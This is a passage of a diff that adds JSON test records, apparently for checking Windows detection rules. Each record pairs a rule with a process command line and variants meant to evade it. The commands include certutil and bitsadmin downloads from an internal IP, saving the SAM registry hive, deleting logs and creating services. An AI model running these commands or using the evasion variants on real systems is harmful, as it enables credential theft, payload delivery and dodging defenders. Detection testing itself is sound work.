+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "bosluk"
+  ],
+  "surum": "v2",
+  "anahtar": "w067"
+ },
+ {
+  "niyet_kural": "cmd_del_execution",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\cmd.exe",
+  "CommandLine": "cmd.exe /c d^el /f /q C:\\temp\\iz.log",
+  "OriginalFileName": "Cmd.Exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "kodlama"
+  ],
+  "surum": "v2",
+  "anahtar": "w068"
+ },
+ {
+  "niyet_kural": "cmd_del_execution",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\cmd.exe",
+  "CommandLine": "cmd.exe /c whoami && del /f /q C:\\temp\\iz.log",
+  "OriginalFileName": "Cmd.Exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "zincir"
+  ],
+  "surum": "v2",
+  "anahtar": "w069"
+ },
+ {
+  "niyet_kural": "sc_create_service",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\sc.exe",
+  "CommandLine": "sc create Svc1 binPath= C:\\t\\s.exe start= auto",
+  "OriginalFileName": "sc.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "temel"
+  ],
+  "surum": "v2",
+  "anahtar": "w070"
+ },
+ {
+  "niyet_kural": "sc_create_service",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\sc.exe",
+  "CommandLine": "sc create Svc1 start= auto binPath= C:\\t\\s.exe",
+  "OriginalFileName": "sc.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "sira"
+  ],
+  "surum": "v2",
+  "anahtar": "w071"
+ },
+ {
+  "niyet_kural": "sc_create_service",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\sc.exe",
+  "CommandLine": "sC CrEaTe sVc1 BiNpAtH= c:\\T\\S.ExE StArT= aUtO",
+  "OriginalFileName": "sc.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "harf"
+  ],
+  "surum": "v2",
+  "anahtar": "w072"
+ },
+ {
+  "niyet_kural": "sc_create_service",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\SysWOW64\\sc.exe",
+  "CommandLine": "C:\\Windows\\SysWOW64\\sc.exe create Svc1 binPath= C:\\t\\s.exe start= auto",
+  "OriginalFileName": "sc.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "yol"
+  ],
+  "surum": "v2",
+  "anahtar": "w073"
+ },
+ {
+  "niyet_kural": "sc_create_service",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\sc.exe",
+  "CommandLine": "sc    create    Svc1    binPath=    C:\\t\\s.exe    start=    auto",
+  "OriginalFileName": "sc.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "bosluk"
+  ],
+  "surum": "v2",
+  "anahtar": "w074"
+ },
+ {
+  "niyet_kural": "sc_create_service",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Users\\Public\\h.exe",
+  "CommandLine": "h.exe create Svc1 binPath= C:\\t\\s.exe start= auto",
+  "OriginalFileName": "sc.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "kodlama"
+  ],
+  "surum": "v2",
+  "anahtar": "w075"
+ },
+ {
+  "niyet_kural": "certutil_download",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\certutil.exe",
+  "CommandLine": "certutil -urlcache -split -f http://10.0.0.5/a.exe a.exe",
+  "OriginalFileName": "CertUtil.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "temel"
+  ],
+  "surum": "v2",
+  "anahtar": "w076"
+ },
+ {
+  "niyet_kural": "certutil_download",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\certutil.exe",
+  "CommandLine": "certutil -f -split -urlcache http://10.0.0.5/a.exe a.exe",
+  "OriginalFileName": "CertUtil.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "sira"
+  ],
+  "surum": "v2",
+  "anahtar": "w077"
+ },
+ {
+  "niyet_kural": "certutil_download",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\certutil.exe",
+  "CommandLine": "cErTuTiL -uRlCaChE -sPlIt -F HtTp://10.0.0.5/A.ExE A.ExE",
+  "OriginalFileName": "CertUtil.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "harf"
+  ],
+  "surum": "v2",
+  "anahtar": "w078"
+ },
+ {
+  "niyet_kural": "certutil_download",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\SysWOW64\\certutil.exe",
+  "CommandLine": "C:\\Windows\\SysWOW64\\certutil.exe -urlcache -split -f http://10.0.0.5/a.exe ..\\a.exe",
+  "OriginalFileName": "CertUtil.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "yol"
+  ],
+  "surum": "v2",
+  "anahtar": "w079"
+ },
+ {
+  "niyet_kural": "certutil_download",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\certutil.exe",
+  "CommandLine": "certutil    -urlcache    -split    -f    http://10.0.0.5/a.exe    a.exe",
+  "OriginalFileName": "CertUtil.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "bosluk"
+  ],
+  "surum": "v2",
+  "anahtar": "w080"
+ },
+ {
+  "niyet_kural": "certutil_download",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Users\\Public\\c.exe",
+  "CommandLine": "c.exe -urlcache -split -f http://10.0.0.5/a.exe a.exe",
+  "OriginalFileName": "CertUtil.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "kodlama"
+  ],
+  "surum": "v2",
+  "anahtar": "w081"
+ },
+ {
+  "niyet_kural": "bitsadmin_download",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+  "CommandLine": "bitsadmin /transfer is1 /download /priority high http://10.0.0.5/a.exe C:\\t\\a.exe",
+  "OriginalFileName": "bitsadmin.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "temel"
+  ],
+  "surum": "v2",
+  "anahtar": "w082"
+ },
+ {
+  "niyet_kural": "bitsadmin_download",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+  "CommandLine": "bitsadmin /transfer is1 /priority high /download http://10.0.0.5/a.exe C:\\t\\a.exe",
+  "OriginalFileName": "bitsadmin.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "sira"
+  ],
+  "surum": "v2",
+  "anahtar": "w083"
+ },
+ {
+  "niyet_kural": "bitsadmin_download",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+  "CommandLine": "bItSaDmIn /TrAnSfEr iS1 /DoWnLoAd /PrIoRiTy hIgH HtTp://10.0.0.5/A.ExE C:\\t\\a.eXe",
+  "OriginalFileName": "bitsadmin.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "harf"
+  ],
+  "surum": "v2",
+  "anahtar": "w084"
+ },
+ {
+  "niyet_kural": "bitsadmin_download",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\SysWOW64\\bitsadmin.exe",
+  "CommandLine": "C:\\Windows\\SysWOW64\\bitsadmin.exe /transfer is1 /download /priority high http://10.0.0.5/a.exe C:\\t\\a.exe",
+  "OriginalFileName": "bitsadmin.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "yol"
+  ],
+  "surum": "v2",
+  "anahtar": "w085"
+ },
+ {
+  "niyet_kural": "bitsadmin_download",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+  "CommandLine": "bitsadmin    /transfer    is1    /download    /priority    high    http://10.0.0.5/a.exe    C:\\t\\a.exe",
+  "OriginalFileName": "bitsadmin.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "bosluk"
+  ],
+  "surum": "v2",
+  "anahtar": "w086"
+ },
+ {
+  "niyet_kural": "bitsadmin_download",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Users\\Public\\b.exe",
+  "CommandLine": "b.exe /transfer is1 /download /priority high http://10.0.0.5/a.exe C:\\t\\a.exe",
+  "OriginalFileName": "bitsadmin.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "kodlama"
+  ],
+  "surum": "v2",
+  "anahtar": "w087"
+ },
+ {
+  "niyet_kural": "csc_susp_dynamic_compilation",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe",
+  "CommandLine": "csc.exe /noconfig /out:C:\\Users\\ali\\AppData\\Local\\Temp\\x.dll C:\\Users\\ali\\AppData\\Local\\Temp\\x.cs",
+  "OriginalFileName": "csc.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "temel"
+  ],
+  "surum": "v2",
+  "anahtar": "w088"
+ },
+ {
+  "niyet_kural": "csc_susp_dynamic_compilation",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe",
+  "CommandLine": "csc.exe C:\\Users\\ali\\AppData\\Local\\Temp\\x.cs /out:C:\\Users\\ali\\AppData\\Local\\Temp\\x.dll /noconfig",
+  "OriginalFileName": "csc.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "sira"
+  ],
+  "surum": "v2",
+  "anahtar": "w089"
+ },
+ {
+  "niyet_kural": "csc_susp_dynamic_compilation",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe",
+  "CommandLine": "cSc.eXe /NoCoNfIg /OuT:C:\\uSeRs\\aLi\\aPpDaTa\\lOcAl\\tEmP\\X.DlL C:\\uSeRs\\aLi\\aPpDaTa\\lOcAl\\tEmP\\X.Cs",
+  "OriginalFileName": "csc.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "harf"
+  ],
+  "surum": "v2",
+  "anahtar": "w090"
+ },
+ {
+  "niyet_kural": "csc_susp_dynamic_compilation",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\csc.exe",
+  "CommandLine": "C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\csc.exe /noconfig /out:C:\\Users\\ali\\AppData\\Local\\Temp\\x.dll C:\\Users\\ali\\AppData\\Local\\Temp\\x.cs",
+  "OriginalFileName": "csc.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "yol"
+  ],
+  "surum": "v2",
+  "anahtar": "w091"
+ },
+ {
+  "niyet_kural": "csc_susp_dynamic_compilation",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe",
+  "CommandLine": "csc.exe    /noconfig    /out:C:\\Users\\ali\\AppData\\Local\\Temp\\x.dll    C:\\Users\\ali\\AppData\\Local\\Temp\\x.cs",
+  "OriginalFileName": "csc.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "bosluk"
+  ],
+  "surum": "v2",
+  "anahtar": "w092"
+ },
+ {
+  "niyet_kural": "csc_susp_dynamic_compilation",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Users\\Public\\d.exe",
+  "CommandLine": "d.exe /noconfig /out:C:\\Users\\ali\\AppData\\Local\\Temp\\x.dll C:\\Users\\ali\\AppData\\Local\\Temp\\x.cs",
+  "OriginalFileName": "csc.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "kodlama"
+  ],
+  "surum": "v2",
+  "anahtar": "w093"
+ },
+ {
+  "niyet_kural": "hostname_execution",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\HOSTNAME.EXE",
+  "CommandLine": "hostname",
+  "OriginalFileName": "hostname.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "temel"
+  ],
+  "surum": "v2",
+  "anahtar": "w094"
+ },
+ {
+  "niyet_kural": "hostname_execution",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\HOSTNAME.EXE",
+  "CommandLine": "hOsTnAmE",
+  "OriginalFileName": "hostname.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "harf"
+  ],
+  "surum": "v2",
+  "anahtar": "w095"
+ },
+ {
+  "niyet_kural": "hostname_execution",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\SysWOW64\\HOSTNAME.EXE",
+  "CommandLine": "C:\\Windows\\SysWOW64\\HOSTNAME.EXE",
+  "OriginalFileName": "hostname.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "yol"
+  ],
+  "surum": "v2",
+  "anahtar": "w096"
+ },
+ {
+  "niyet_kural": "hostname_execution",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\HOSTNAME.EXE",
+  "CommandLine": "hostname    ",
+  "OriginalFileName": "hostname.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "bosluk"
+  ],
+  "surum": "v2",
+  "anahtar": "w097"
+ },
+ {
+  "niyet_kural": "hostname_execution",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Users\\Public\\a.exe",
+  "CommandLine": "a.exe",
+  "OriginalFileName": "hostname.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "kodlama"
+  ],
+  "surum": "v2",
+  "anahtar": "w098"
+ },
+ {
+  "niyet_kural": "reg_dumping_sensitive_hives",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\reg.exe",
+  "CommandLine": "reg save HKLM\\SAM C:\\t\\sam.hiv",
+  "OriginalFileName": "reg.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "temel"
+  ],
+  "surum": "v2",
+  "anahtar": "w099"
+ },
+ {
+  "niyet_kural": "reg_dumping_sensitive_hives",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\reg.exe",
+  "CommandLine": "rEg sAvE HkLm\\sAm c:\\T\\SaM.HiV",
+  "OriginalFileName": "reg.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "harf"
+  ],
+  "surum": "v2",
+  "anahtar": "w100"
+ },
+ {
+  "niyet_kural": "reg_dumping_sensitive_hives",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\SysWOW64\\reg.exe",
+  "CommandLine": "C:\\Windows\\SysWOW64\\reg.exe save HKLM\\SAM ..\\sam.hiv",
+  "OriginalFileName": "reg.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "yol"
+  ],
+  "surum": "v2",
+  "anahtar": "w101"
+ },
+ {
+  "niyet_kural": "reg_dumping_sensitive_hives",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\reg.exe",
+  "CommandLine": "reg    save    HKLM\\SAM    C:\\t\\sam.hiv",
+  "OriginalFileName": "reg.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "bosluk"
+  ],
+  "surum": "v2",
+  "anahtar": "w102"
+ },
+ {
+  "niyet_kural": "reg_dumping_sensitive_hives",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Users\\Public\\g.exe",
+  "CommandLine": "g.exe save HKLM\\SAM C:\\t\\sam.hiv",
+  "OriginalFileName": "reg.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "eslestirilmis",
+  "alt_grup": [
+   "kodlama"
+  ],
+  "surum": "v2",
+  "anahtar": "w103"
+ }
+]
